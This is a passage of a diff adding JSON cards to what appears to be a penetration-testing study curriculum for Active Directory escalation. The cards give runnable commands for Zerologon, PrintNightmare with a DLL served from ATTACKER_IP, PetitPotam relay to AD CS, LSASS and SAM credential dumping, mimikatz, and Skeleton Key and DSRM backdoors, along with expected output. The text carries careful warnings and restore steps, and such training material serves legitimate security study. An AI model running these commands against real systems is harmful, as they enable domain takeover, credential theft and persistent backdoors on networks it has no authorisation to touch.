+    "explanation": "Test only. This authenticates with the Netlogon flaw and stops, changing nothing. If it reports not vulnerable, this card is finished"
+   },
+   {
+    "cmd": "python3 cve-2020-1472-exploit.py dc01 $DC_IP",
+    "explanation": "The exploit. It sets the DC's machine account password to empty in AD and nowhere else, which is what breaks things — do not run it without having read the interpretation below"
+   },
+   {
+    "cmd": "impacket-secretsdump -just-dc -no-pass domain.local/'dc01$'@$IP",
+    "explanation": "DCSync as the DC's own machine account with an empty password. Capture the full dump, including the machine account's existing hex password, which is what you need for the restore"
+   },
+   {
+    "cmd": "python3 restorepassword.py domain.local/dc01@dc01 -target-ip $IP -hexpass '<ORIGINAL_HEX>'",
+    "explanation": "Restore the original machine account password from the hex value in the dump. This is not optional — until it succeeds the DC is in a broken state"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "CVE-2020-1472 (Zerologon)",
+    "url": "https://github.com/dirkjanm/CVE-2020-1472"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether this DC is still vulnerable to the Netlogon authentication bypass, with the understanding that exploiting it blanks the DC's machine account password and can break the domain.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "The DC's NetBIOS name and IP; no credential at all is required, which is what made this bug severe",
+    "need": "dc"
+   },
+   {
+    "text": "The vulnerability CONFIRMED by the tester first — never run the exploit on an unverified host"
+   },
+   {
+    "text": "A plan for restoring the machine password, and the original hex value captured from the dump, before you exploit"
+   },
+   {
+    "text": "The exploit scripts downloaded — none of them are installed here"
+   }
+  ],
+  "expected": "The tester prints either 'Success! DC can be fully compromised by a Zerologon attack' or that the DC is not vulnerable after its attempt limit. The exploit prints that it performed the authentication and that the password was reset to an empty value. secretsdump with -no-pass returns the NTDS dump, within which the DC's own machine account hash and its plaintext hex password appear. restorepassword.py prints that the password was restored successfully.",
+  "interpretation": "This is the most dangerous command in the curriculum and it is not a routine step. The exploit sets the domain controller's machine account password to empty in Active Directory, while the copy stored in the DC's local registry keeps the old value. From that moment the DC's own copies of its credentials disagree with the directory, which breaks replication, Group Policy and in practice the trust relationship the whole domain depends on. A DC left in that state can stop authenticating anything, and if the machine is rebooted or reverted before you restore the password you may have destroyed the AD set you were being examined on. So: do not run it speculatively, do not run it to see what happens, and do not run it before you have exhausted the ACL, delegation, ADCS, credential-reuse and coercion paths. Run the tester first and take its answer. The bug was patched in August 2020 and the enforcement change in February 2021 closed it completely, so on anything resembling a current build the expected and correct result is 'not vulnerable', recorded as a complete negative. If you do exploit, the order matters. Dump immediately, because the empty password is your only way back in, and make sure the dump includes the machine account's hex password — that value is the input to the restore, and without it you cannot put the DC back. Then restore, and verify by authenticating normally. Note that the DCSync step must target the DC itself, so $IP has to be the DC, and the account name carries a trailing dollar and must be quoted so the shell does not eat it. Finally, be honest in the report: state that the DC's machine password was reset and restored, and when.",
+  "decision": [
+   {
+    "set": "done_none",
+    "when": "The tester reports the DC is not vulnerable — COMPLETE, and the right outcome on any patched domain. Do not run the exploit"
+   },
+   {
+    "set": "done_find",
+    "when": "Vulnerable, exploited, hashes dumped AND the machine account password successfully restored and verified — all four, or this is not done"
+   },
+   {
+    "set": "review",
+    "when": "Exploited and the restore has not yet succeeded — the DC is in a broken state. Stop everything else and fix this before it is rebooted"
+   },
+   {
+    "set": "blocked",
+    "when": "Tooling not installed, or you have no captured hex password to restore with — do not exploit until both are in place"
+   }
+  ],
+  "conditional": {
+   "when": "the DC is missing the August 2020 update for CVE-2020-1472 — essentially never on a current build. Treat this as a last resort after every ACL, delegation, ADCS and credential path has failed, and only when you accept the risk of breaking the DC"
+  },
+  "install": "None of these scripts are installed. zerologon_tester.py, cve-2020-1472-exploit.py and restorepassword.py all come from https://github.com/dirkjanm/CVE-2020-1472 and SecuraBV's checker. impacket-secretsdump is already present.",
+  "scope": "domain"
+ },
+ {
+  "id": "v3-adx-4",
+  "phase": "AD Set: Domain Escalation",
+  "title": "PrintNightmare (CVE-2021-1675/34527)",
+  "description": "If the Print Spooler service is running on a target, you can add a local admin or get RCE. Works for both local privesc and remote domain escalation.",
+  "commands": [
+   {
+    "cmd": "impacket-rpcdump $IP | grep -i 'MS-RPRN\\|MS-PAR'",
+    "explanation": "The spooler check with the tool that is actually installed: dump the host's RPC endpoints and look for the print interfaces. Nothing printed means no spooler exposed, and you stop here"
+   },
+   {
+    "cmd": "python3 CVE-2021-1675.py domain.local/user:password@$IP '\\\\ATTACKER_IP\\share\\evil.dll'",
+    "explanation": "The exploit: point the spooler at a DLL on your SMB share so it loads it as SYSTEM. Start the SMB server before this, and build the DLL yourself"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "CVE-2021-1675 (PrintNightmare)",
+    "url": "https://github.com/cube0x0/CVE-2021-1675"
+   },
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Windows PrivEsc: PrintNightmare",
+    "url": "https://www.hackingarticles.in/windows-privilege-escalation-printnightmare/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Check without credentials whether a host exposes the print spooler interfaces, and if the host is also unpatched, use the spooler to run a DLL as SYSTEM.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A reachable host with SMB open. These commands use $IP: this is a host-specific attack, not a domain query",
+    "need": "target"
+   },
+   {
+    "text": "A credential for the exploit stage, even though the unauthenticated check needs none",
+    "need": "cred"
+   },
+   {
+    "text": "An SMB share of your own serving the DLL, reachable from the target at ATTACKER_IP"
+   },
+   {
+    "text": "An exploit script downloaded in advance — none are installed here"
+   }
+  ],
+  "expected": "The rpcdump grep prints one or two lines naming MS-RPRN (Print System Remote Protocol) or MS-PAR (Print System Asynchronous Remote Protocol) with their bindings, or prints nothing when neither is exposed. The exploit prints its stages and ends by indicating the driver was installed, at which point the DLL executes as SYSTEM on the target.",
+  "interpretation": "Read the check as what it is: the presence of MS-RPRN or MS-PAR proves only that the Print Spooler service is running and reachable. It is an indicator to investigate, not proof of exploitability. Since the July 2021 patches, and with RestrictDriverInstallationToAdministrators set by default on current builds, a host can show both interfaces and still refuse every driver load — so expect an access-denied part way through on anything up to date, and record that as a complete negative rather than retrying with a second script. Spend a few minutes here on an old-looking host and move on. The unauthenticated form of the check is the one to try first because it costs nothing, but an anonymous RPC bind is often refused; a bind failure is not the same as no spooler, so fall back to the authenticated check before concluding. On the exploit side every common failure is on your end of the connection. The DLL must be fetchable from the TARGET over SMB by exactly the UNC path you typed, so start the SMB server first, use your tunnel address for ATTACKER_IP, and check the server's log for an inbound connection from the target — if there is none, the target never tried to fetch, which is a networking or SMB-dialect problem and not an exploit problem. The payload is yours to build; these commands only tell the spooler where to look. And the attack can hang or kill the spooler, so a host that goes quiet on 445 afterwards has been damaged, not conquered.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SYSTEM execution on the target — collect the shell or confirm the administrator you added"
+   },
+   {
+    "set": "done_none",
+    "when": "No print interface exposed, or exposed and the driver load refused — the host is patched or hardened. COMPLETE"
+   },
+   {
+    "set": "review",
+    "when": "The anonymous check was refused, or the exploit ran silently with nothing back — try the authenticated check and read the smbserver log before judging"
+   },
+   {
+    "set": "blocked",
+    "when": "No exploit script installed, or the spooler stopped responding after an attempt — install tooling, or leave the host and take another path"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rpcdump.py @$IP | grep -i 'MS-RPRN\\|MS-PAR'",
+    "explanation": "The same check written as the raw impacket script name, with @$IP for an anonymous bind and no credential",
+    "note": "rpcdump.py is not on PATH here — the installed wrapper is impacket-rpcdump. An anonymous bind may be refused on a hardened host, in which case use the authenticated form on the other PrintNightmare card."
+   },
+   {
+    "cmd": "python3 printnightmare.py -dll '\\\\ATTACKER_IP\\share\\adduser.dll' domain.local/user:password@$IP",
+    "explanation": "A second exploit implementation whose payload adds a local administrator rather than giving a shell",
+    "note": "printnightmare.py is not installed. The DLL still has to be yours and reachable over SMB from the target."
+   }
+  ],
+  "conditional": {
+   "when": "the spooler check shows MS-RPRN or MS-PAR AND the host is unpatched for CVE-2021-1675 / CVE-2021-34527. Patched since July 2021 and hardened by default since, so the usual outcome on a current host is a negative"
+  },
+  "install": "Neither exploit is installed, and rpcdump.py is not on PATH. Use impacket-rpcdump for the check; clone https://github.com/cube0x0/CVE-2021-1675 for the exploit (it needs that repo's patched impacket). impacket-smbserver, which you need to serve the DLL, is already present."
+ },
+ {
+  "id": "v3-adx-5",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Coercion attacks — PetitPotam & DFSCoerce",
+  "description": "Force the DC (or any machine) to authenticate to your listener. Relay this auth to ADCS for a certificate, then use the cert to become DA. Extremely powerful when ADCS is present.",
+  "commands": [
+   {
+    "cmd": "impacket-ntlmrelayx -t http://ca-server/certsrv/certfnsh.asp -smb2support --adcs --template DomainController",
+    "explanation": "Start the relay listener FIRST and leave it running. It waits for the coerced machine authentication and spends it on an AD CS certificate request as that machine account. ca-server and the template name are placeholders"
+   },
+   {
+    "cmd": "python3 PetitPotam.py ATTACKER_IP $DC_IP",
+    "explanation": "Then coerce: ask the DC's MS-EFSRPC interface to touch a path on your host, which makes it authenticate to you as its own machine account. No credential needed, which is why this is worth trying first"
+   },
+   {
+    "cmd": "certipy-ad auth -pfx dc01.pfx -dc-ip $DC_IP",
+    "explanation": "Authenticate with the certificate the relay captured and read back the DC machine account's NT hash, which is then a DCSync credential"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PetitPotam",
+    "url": "https://github.com/topotam/PetitPotam"
+   },
+   {
+    "label": "DFSCoerce",
+    "url": "https://github.com/Wh04m1001/DFSCoerce"
+   },
+   {
+    "label": "Coercer",
+    "url": "https://github.com/p0dalirius/Coercer"
+   },
+   {
+    "label": "krbrelayx",
+    "url": "https://github.com/dirkjanm/krbrelayx"
+   }
+  ],
+  "kind": "check",
+  "objective": "Force the domain controller to authenticate to a listener you control, and relay that authentication somewhere that will hand you a privileged credential.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A relay target identified: an AD CS server with HTTP or HTTPS enrollment enabled, found by certipy find or the nxc ldap adcs module",
+    "need": "domain"
+   },
+   {
+    "text": "ATTACKER_IP reachable from the DC — the DC has to be able to connect back to you, which rules this out from behind an unrouted pivot"
+   },
+   {
+    "text": "The DC's IP, which is what you coerce, so $DC_IP must be set",
+    "need": "dc"
+   },
+   {
+    "text": "The coercion scripts downloaded — none of them are installed here"
+   }
+  ],
+  "expected": "ntlmrelayx prints that it is setting up the relay servers and then, when the coercion lands, logs an incoming SMB connection from the DC, an authentication as DOMAIN\\DC01$, the certificate request, and 'Base64 certificate of user shell' or a saved .pfx. The coercion script itself prints the RPC call it made and usually an error code at the end — that error is normal and does not mean it failed. certipy auth prints the NT hash for the machine account.",
+  "interpretation": "Get the order right or nothing works: the listener must be running before you coerce, because the authentication arrives once and is not replayed. Coercion by itself is not an attack. All it does is make the DC connect to you and authenticate as its own machine account; its value is entirely in what you relay that authentication to, and on an exam box that is almost always AD CS web enrollment. If there is no AD CS endpoint, no HTTP enrollment, or no reachable relay target, successful coercion gains you nothing but a logged connection — so confirm the relay target exists before spending time here. The coercion script's own output is misleading in a specific way: PetitPotam typically ends with an RPC error such as ERROR_BAD_NETPATH, and that is the expected result of asking the DC to open a path that is not a real share. Judge success by what appears in the ntlmrelayx log, never by the coercion script's exit message. Conversely a clean-looking coercion with nothing in the relay log usually means the DC cannot route back to ATTACKER_IP, which is the most common failure and is a network problem on your side. Patch state varies by interface, which is why there are three coercion commands here. The unauthenticated MS-EFSRPC path was restricted in August 2021, the authenticated path often survived it, and MS-DFSNM was fixed separately — so a negative on one is not a negative on coercion generally. Note also that relaying machine authentication to LDAP on the DC is blocked by signing and channel binding on current builds, which is exactly why the AD CS HTTP endpoint is the target here. What you end with is the DC's machine account hash: that is a DCSync credential, not a shell, so the next card is DCSync.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Coerced authentication relayed and a certificate or machine hash obtained — go straight to DCSync with it"
+   },
+   {
+    "set": "done_none",
+    "when": "Every coercion interface tried, the DC does not answer any of them, or there is no relay target in the domain — COMPLETE, coercion is not a path here"
+   },
+   {
+    "set": "review",
+    "when": "The coercion script ran and nothing reached the listener — check that the DC can route to ATTACKER_IP and that the listener was up first, before trying another interface"
+   },
+   {
+    "set": "blocked",
+    "when": "Scripts not installed, or you are behind a pivot the DC cannot connect back through — fix the callback path or take another route"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "python3 PetitPotam.py -u user -p password -d domain.local ATTACKER_IP $DC_IP",
+    "explanation": "The same coercion with a credential, for when the unauthenticated path is patched — authenticated MS-EFSRPC coercion often still works after the August 2021 fix",
+    "note": "Not installed. Needs any valid domain credential."
+   },
+   {
+    "cmd": "python3 dfscoerce.py -u user -p password -d domain.local ATTACKER_IP $DC_IP",
+    "explanation": "DFSCoerce: the same idea over the MS-DFSNM interface. Worth trying when PetitPotam is blocked, because the two were patched separately",
+    "note": "Not installed. Coercer is a useful alternative that tries many interfaces at once."
+   }
+  ],
+  "conditional": {
+   "when": "there is somewhere worth relaying to — in practice an AD CS web enrollment endpoint (ESC8) — AND the DC still answers one of the coercion RPC interfaces. MS-EFSRPC coercion was restricted from August 2021 onward, so check with credentials and with DFS before concluding coercion is dead"
+  },
+  "scope": "domain"
+ },
+ {
+  "id": "v3-adx-6",
+  "phase": "AD Set: Domain Escalation",
+  "title": "LSASS credential dump methods",
+  "description": "Multiple ways to dump credentials from LSASS process memory. Try these on every compromised Windows host — cached domain creds, NTLM hashes, and Kerberos tickets.",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
+    "explanation": "Remote LSA secrets dump over SMB: service account passwords, autologon credentials and cached domain logons, without dropping anything on the host"
+   },
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
+    "explanation": "The fuller remote dump — local SAM, LSA secrets and cached domain credentials in one go. The usual first move once you have admin on a host"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "kind": "check",
+  "objective": "Harvest the credentials cached on a Windows host you already own — NT hashes, service account passwords and Kerberos tickets — to find the account that moves you onward.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Local administrator or SYSTEM on the target host",
+    "need": "root"
+   },
+   {
+    "text": "A credential or hash that grants that access, for the remote methods",
+    "need": "cred"
+   },
+   {
+    "text": "Host-specific: these target $IP, the machine you own, not the domain",
+    "need": "target"
+   }
+  ],
+  "expected": "The --lsa run prints the host's LSA secrets: DPAPI keys, any _SC_<service> entries with a service account's cleartext password, and cached domain logon hashes (DCC2). secretsdump prints the SAM rows as user:RID:lm:nt:::, then the LSA block, then cached credentials. pypykatz prints per logon session: username, domain, NT hash, and sometimes a plaintext from wdigest or credman.",
+  "interpretation": "Read the three kinds of credential apart, because they are not interchangeable. Local SAM hashes are usable with pass-the-hash but only against that host and others sharing the password, and only with --local-auth. LSA secrets are the best prize here: a service account's password appears in cleartext, and service accounts are often domain accounts with rights elsewhere. Cached domain credentials (the DCC2 or 'mscash' entries) cannot be used for pass-the-hash at all — they are a separate, slow-to-crack format, so do not waste time trying to relay them. LSASS itself gives you NT hashes for every session on the box and, occasionally, plaintext. The remote methods are the ones to prefer: they need no upload, no AV evasion and no cleanup. Reach for a dump-and-parse only when the remote dump is refused or when you want tickets as well as hashes. If you do dump, dump and parse offline rather than running a credential tool on the target — it is quieter and it means a failed parse costs you nothing. Expect specific failures. ACCESS_DENIED on the remote dump means your account is not actually local admin on this host, which is a finding about the account. An empty LSASS parse usually means a protected process or a truncated dump, not an empty machine. And a freshly rebooted host has almost nothing in memory, so a thin result may just mean nobody has logged in since. Finally, the point of this card is the next hop: the credential you want is the one belonging to a user or service that has rights on a host you do not yet own, so check every account you find against the domain before moving on.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Credentials recovered — validate each against the domain and the other hosts, and record which account came from where"
+   },
+   {
+    "set": "done_none",
+    "when": "The dumps ran and produced only the local accounts you already had, with no domain credentials cached — complete, this host is a dead end for credentials"
+   },
+   {
+    "set": "review",
+    "when": "A dump was taken but parsing gives little or nothing — the dump may be truncated or the process protected; retry the remote method instead"
+   },
+   {
+    "set": "blocked",
+    "when": "ACCESS_DENIED everywhere — you do not have administrative access on this host yet, so do local privilege escalation first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass.dmp full",
+    "explanation": "[WIN] Dump LSASS with a signed DLL that ships with Windows, so nothing has to be uploaded. Then exfiltrate the .dmp and parse it offline",
+    "note": "The comma placement after comsvcs.dll is part of the syntax. Needs SYSTEM in practice, Defender watches LSASS handle opens closely, and the dump file is large — delete it afterwards."
+   },
+   {
+    "cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+    "explanation": "[WIN] Procdump from Sysinternals: signed, often tolerated by AV, writes the same kind of dump for offline parsing",
+    "note": "Must be transferred to the target first; it is not in Kali's windows-resources. -accepteula avoids the licence prompt hanging."
+   },
+   {
+    "cmd": "pypykatz lsa minidump lsass.dmp",
+    "explanation": "Parse a dump you brought back, on Kali, with no Windows tooling involved. This is the safe half of the dump-then-parse pattern",
+    "note": "pypykatz is installed. Dumps from newer Windows builds sometimes parse incompletely — check you got hashes and not just structure."
+   }
+  ],
+  "conditional": {
+   "when": "you have local administrator or SYSTEM on a Windows host. Everything here needs that first, and nothing here escalates you on the host itself"
+  },
+  "seeAlso": [
+   {
+    "id": "v3-wpe-2",
+    "title": "SeDebugPrivilege exploitation",
+    "why": "how SeDebugPrivilege is obtained in the first place"
+   }
+  ]
+ },
+ {
+  "id": "v3-adx-7",
+  "phase": "AD Set: Domain Escalation",
+  "title": "Mimikatz reference commands",
+  "description": "Mimikatz is the Swiss Army knife for Windows credential attacks. Run from a compromised Windows host with admin privileges. Key modules for OSCP exam scenarios.",
+  "commands": [
+   {
+    "cmd": "privilege::debug",
+    "explanation": "Enable SeDebugPrivilege in the current token. Required before the sekurlsa modules, and the first thing to run in any mimikatz session"
+   },
+   {
+    "cmd": "sekurlsa::logonpasswords",
+    "explanation": "[WIN · mimikatz] The workhorse: NT hashes for every logon session, plus Credential Manager plaintexts and wdigest passwords where wdigest is enabled. Needs local admin with debug privilege, not SYSTEM"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   }
+  ],
+  "kind": "reference",
+  "objective": "Look up the right mimikatz module for the credential you want and the privilege level each one actually requires.",
+  "env": "windows",
+  "expected": "privilege::debug answers \"Privilege '20' OK\". sekurlsa::logonpasswords prints a block per authentication package per session, with Username, Domain, NTLM and SHA1 fields, and a Password field that reads (null) unless wdigest or Credential Manager holds a plaintext. lsadump::sam prints RID and NTLM per local user. sekurlsa::tickets /export writes one .kirbi file per ticket and lists them.",
+  "interpretation": "The privilege requirements are the part people get wrong, and they differ per module: the sekurlsa family needs local administrator with SeDebugPrivilege enabled, lsadump::sam needs SYSTEM because the hive is locked, and lsadump::dcsync needs neither — it needs replication rights in the directory and will work as a plain domain user who has been granted them. If privilege::debug fails, you are not elevated, and nothing after it will work. Two realities to plan around. Defender detects mimikatz by signature on sight, so on a current Windows host you will often not get it running at all, and the impacket and NetExec equivalents from Kali are both quieter and less work. A Password field reading (null) is the normal, correct result on anything since Server 2012 R2, where wdigest no longer caches plaintexts — so take the NTLM hash and use it with pass-the-hash rather than hunting for a cleartext that is not there. Mimikatz also reads only what is in memory now: a freshly rebooted host holds one session, and the interesting credential may simply not be loaded. Finally, mind the build. Mimikatz is version-sensitive against Windows internals, and an old binary on a new host produces empty or malformed output that looks like an empty machine; if the structure parses but the hashes do not, suspect the binary before the host.",
+  "alternatives": [
+   {
+    "cmd": "lsadump::dcsync /user:domain\\Administrator",
+    "explanation": "[WIN · mimikatz] DCSync from a Windows host: replicate one account's secrets straight out of the DC over DRSUAPI. Runs from any domain-joined machine, but needs replication rights on the domain object",
+    "note": "Needs Domain Admin or the DS-Replication-Get-Changes rights, not SYSTEM. The equivalent from Kali is impacket-secretsdump, which is usually easier."
+   },
+   {
+    "cmd": "lsadump::sam",
+    "explanation": "[WIN · mimikatz] Local SAM hashes from the registry hives. This one genuinely needs SYSTEM, because the SAM hive is locked by the OS",
+    "note": "Get SYSTEM first — token::elevate inside mimikatz, or come in via impacket-psexec."
+   },
+   {
+    "cmd": "kerberos::ptt ticket.kirbi",
+    "explanation": "[WIN · mimikatz] Pass-the-ticket: load a .kirbi ticket into the current logon session so native Windows tools use it",
+    "note": "The ticket must not be expired, and it only applies to the session you injected it into."
+   },
+   {
+    "cmd": "sekurlsa::tickets /export",
+    "explanation": "[WIN · mimikatz] Export every Kerberos ticket in memory to .kirbi files in the working directory. Local admin with debug privilege is enough",
+    "note": "Writes files to disk in the current directory. Look for a ticket belonging to a more privileged account than yours."
+   }
+  ]
+ },
+ {
+  "id": "v3-adx-8",
+  "phase": "AD Set: Domain Escalation",
+  "title": "AD persistence — Skeleton Key & DSRM",
+  "description": "If you compromise the DC and want backup access during the exam, Skeleton Key lets any password work alongside the real one. DSRM gives local admin on the DC.",
+  "commands": [
+   {
+    "cmd": "privilege::debug\nmisc::skeleton",
+    "explanation": "[WIN · mimikatz] Patch LSASS in memory so that the password 'mimikatz' is accepted for every account alongside the real one. Nothing on disk changes"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u Administrator -p 'mimikatz' -d domain.local",
+    "explanation": "Verify it from Kali by authenticating as any domain account with that password. If this fails, the patch did not take"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "kind": "check",
+  "objective": "Decide whether you need a backup way back into a DC you already own, and if so install one in a way you can account for.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "Administrative access on the domain controller already — everything here assumes the DC is yours",
+    "need": "root"
+   },
+   {
+    "text": "A shell on the DC itself; these commands run on Windows, not from Kali",
+    "need": "shell"
+   },
+   {
+    "text": "Proof already captured, so you are not risking a working position for a backup one"
+   }
+  ],
+  "expected": "misc::skeleton prints 'Patch OK for template ...' when it succeeds. The nxc verification prints a success line, with (Pwn3d!) if that account is an administrator. ntdsutil walks through its prompts and confirms the DSRM password was reset. reg add prints 'The operation completed successfully'.",
+  "interpretation": "Be clear about whether you need this at all. On the OSCP, points come from proof files, and persistence earns none — so the honest answer on most exams is that this card is not applicable, and recording it as such is correct rather than lazy. The case for it is narrow: you own the DC, you expect to lose the credential you used, and you cannot simply keep the hash. Even then, a golden ticket from the krbtgt hash does the same job with nothing installed on the host. The two techniques here carry very different costs. Skeleton Key patches LSASS in memory only, so it leaves no file and disappears on reboot — which also means it is useless as insurance against a revert, and the DC being restarted is exactly when you would want it. It also requires the DC to be running without LSA protection, and it breaks on hosts with Credential Guard or RunAsPPL enabled. DSRM is the opposite: it is a durable change to the directory and the registry, it survives reboots, and you cannot read back the value you overwrote, so you cannot cleanly restore it. On a shared or examined environment that is a change you have to declare. Practical points: mimikatz needs debug privilege and will be flagged by Defender, the ntdsutil sequence is several interactive prompts and not a single command line, and DsrmAdminLogonBehavior set to 2 permits network logon as the DSRM account, which is a deliberate weakening of the DC. Whatever you do here, write down exactly what you changed, undo it when you are finished, and mention it in the report.",
+  "decision": [
+   {
+    "set": "na",
+    "when": "You hold a stable credential or the krbtgt hash and do not need a backdoor — the normal and correct outcome on an exam"
+   },
+   {
+    "set": "done",
+    "when": "A backup access method installed, verified, and recorded along with how to remove it"
+   },
+   {
+    "set": "review",
+    "when": "The Skeleton Key patch reports OK and authentication with it fails — suspect LSA protection or Credential Guard on the DC"
+   },
+   {
+    "set": "blocked",
+    "when": "Not administrator on the DC, or mimikatz will not run — this card needs the DC first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ntdsutil\n\"set dsrm password\"\n\"reset password on server null\"\nq\nq",
+    "explanation": "[WIN] Set the DSRM account's password from the DC. That gives you a local administrator login on the DC that is independent of the domain",
+    "note": "This is a real, persistent change to the DC, entered as several ntdsutil prompts rather than one line. Note the original state — you cannot read the old DSRM password back."
+   },
+   {
+    "cmd": "reg add HKLM\\System\\CurrentControlSet\\Control\\Lsa /v DsrmAdminLogonBehavior /t REG_DWORD /d 2",
+    "explanation": "[WIN] Allow the DSRM account to be used over the network, which it cannot be by default",
+    "note": "A registry change on the DC that weakens its security and persists across reboots. Record it and undo it."
+   }
+  ],
+  "conditional": {
+   "when": "you already have administrative access on the DC and have a specific reason to fear losing it. The OSCP awards no points for persistence, so on the exam this is a contingency, not a step"
+  }
+ },
+ {
+  "id": "v3-adx-9",
+  "phase": "AD Set: Domain Escalation",
+  "title": "KrbRelayUp — local privesc via Kerberos relay",
+  "description": "If LDAP signing is not enforced (common default), use KrbRelayUp for local privilege escalation on any domain-joined machine. Creates a machine account, sets RBCD, and impersonates admin.",
+  "commands": [
+   {
+    "cmd": "KrbRelayUp.exe relay -Domain domain.local -CreateNewComputerAccount -ComputerName FAKEPC$ -ComputerPassword 'P@ssw0rd!'",
+    "explanation": "[WIN] Step one on the target: relay the local Kerberos authentication to LDAP, create a computer account you control and write RBCD on this machine"
+   },
+   {
+    "cmd": "KrbRelayUp.exe spawn -m rbcd -d domain.local -dc dc01.domain.local -cn FAKEPC$ -cp 'P@ssw0rd!'",
+    "explanation": "[WIN] Step two: use that RBCD entry to get a service ticket as an administrator and spawn a SYSTEM shell locally. dc01.domain.local must be the DC's real FQDN"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "KrbRelayUp",
+    "url": "https://github.com/Dec0ne/KrbRelayUp"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether this domain-joined Windows host lets you relay your own machine's Kerberos authentication into local SYSTEM, which needs LDAP signing unenforced and an unpatched host.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell as any domain user on a domain-joined Windows host",
+    "need": "shell"
+   },
+   {
+    "text": "LDAP signing and channel binding not enforced on the DC — this is the precondition that decides the card",
+    "need": "dc"
+   },
+   {
+    "text": "MachineAccountQuota above zero, since the tool creates a computer account; the nxc ldap maq module reports it",
+    "need": "domain"
+   },
+   {
+    "text": "The binary transferred to the target — it is not in Kali"
+   }
+  ],
+  "expected": "The relay step prints that it created the computer account, relayed the authentication to LDAP and wrote msDS-AllowedToActOnBehalfOfOtherIdentity on the local machine. The spawn step prints the S4U exchanges and opens a new console running as nt authority\\system. A working signing check reports whether signing and channel binding are required or enforced.",
+  "interpretation": "This is a local privilege escalation on a domain-joined host, not a domain escalation, so be clear what you are buying: SYSTEM on the machine you are already standing on, which then lets you dump its credentials. Three preconditions decide whether it can work at all, and checking them costs far less than trying. LDAP signing and channel binding must not be enforced, because the attack relays Kerberos authentication into LDAP. MachineAccountQuota must be above zero, because it creates a computer account. And the host must be missing the 2022 updates that addressed Kerberos relay — Microsoft fixed this class of attack, so on a current build the expected outcome is failure, and that is a complete negative rather than a tooling problem. Note that the documented check here does not work on the installed NetExec: the ldap-checker module is marked removed in 1.5.1, so the command will error out, and an error from it tells you nothing about signing. Establish the signing state another way before concluding the precondition holds. Practically, the tool is a .NET binary that Defender detects, it has to run on the target rather than from Kali, and it leaves two durable artefacts behind: a computer account in the domain and an RBCD entry on the host. Record both. If the relay step fails with an LDAP error about signing or binding, that is the precondition answering you, and no amount of retrying will change it — go to the ordinary Windows local privilege escalation checks instead.",
